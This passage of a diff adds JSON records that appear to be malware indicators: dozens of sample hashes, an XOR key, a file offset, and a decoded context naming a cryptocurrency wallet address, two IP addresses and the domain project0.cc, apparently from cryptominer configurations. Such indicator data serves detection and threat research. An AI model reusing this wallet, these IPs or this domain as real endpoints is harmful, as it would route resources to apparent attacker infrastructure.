+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "72e41fb52fcf27e053be026d389dc31a7834aa8a4cf339464b86be7e6ef9304e",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "7620e6a995b46fef7f2de8b214deceb27ef1a6cdd56ec05b763f0fcb30c4514b",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "805ac9c67e7b44520283963ac357d6f2b9a84291a0086ac4e02caf56aeaeed23",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "860d255074ca495bf5d5fd4820d3a3f2fd47135bdafd1b5ed499f0096b04ebc8",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "8e9db283c40447a6625a2f1b6b992375537f7a9aaed16e0246093314d9780906",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "9066ac0e2cc708b8cf5ced8e5b7d9d754f848c5769521a2db252bf518616ef33",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "9c1706f25c502852bbc7b7bb9477392e17d9e7f6e33c9aec3a8a7ffa04a74a6c",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "9fa061a2a90c76666b98a8b17c868ddcabc49f1a148127841d6b7b42ff3a8c2a",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "a151d3f4f2422531f30a843ffb35479596c86722bb103bdf8591105687f9b125",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "a5b2eb64fecaf7b4ce2b0d725af3c520831948ace1be8ed4f328c5659197aaca",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "a5dadf433285eb21ab5c812fd45535cf079cc1759d16b7b71f41ae21e7fdf468",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "a8a4c7376a27c9b5ad8cdc6a0fd970b77e28843b2a0349f4e1b49ad5bdcdf6d7",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "ad2c2ec738ac3b8e517ccc21b33167316434fb0cb27af247d4087a30820aa66a",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "b12707c4816bbf164af26123381987d75f4a21cc35bf336fcb654e4021dabed3",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "b65b8dd173d10c56ee2193b6cda16d4ad0912de28ed98cf36d46023fcc78a793",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "bed425cc39e5c77658c5ef3867315ae20ae3b310529312097d7f7b0576de68fa",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "c4267b376a0d4b9153ea0d44d5986cd469bd36beb3fd16dfe79c12148c54b5d1",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "c49329d77b33ee4d06ceff565397782152e5d0765bbb5a40e55a56e8833939c8",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "c515ecb25517f606101441832fe912e22c75fcf80670dd005ff06b8a850e07f9",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "c69d65e5466e0250397b496ae02437f15d1eb0e0798cc40e5b271c3c3d08f5ba",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "cd20c8b7730560255d022b33fe591b02fae4cf5116cc5bfd11f2c50257ac2128",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "cfebe1f86d0cb6d12d923dfd8126c31a99076f0a77e8c2a37ae429c00082e345",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "d2295c847345f9cbbb44a61466002ecb02ba68a02bc39145d01895bc622b6aee",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "d307f8aa10680b823b8f329df9948d4201c3cba5ca14fd9b11949285ceddfe3d",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "e3fcfcf7146caed0b23e2a2e2ecaa4d0b4ed898c74bc8ac6d5bf95bd28c65589",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "e809d312fca092e290f1fe2ce4e4bbe87b2abfa0fe0fef884bab3b2a6c57e7a3",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "f0b6342ff02447a2f598e50ceb7f0a01780cd45eda64ac08faa8f6f847ba2185",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "f609b7d911ffd85f90fa6cbb8575a9db5c5a235b58182e31a85a5c767910e1f1",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
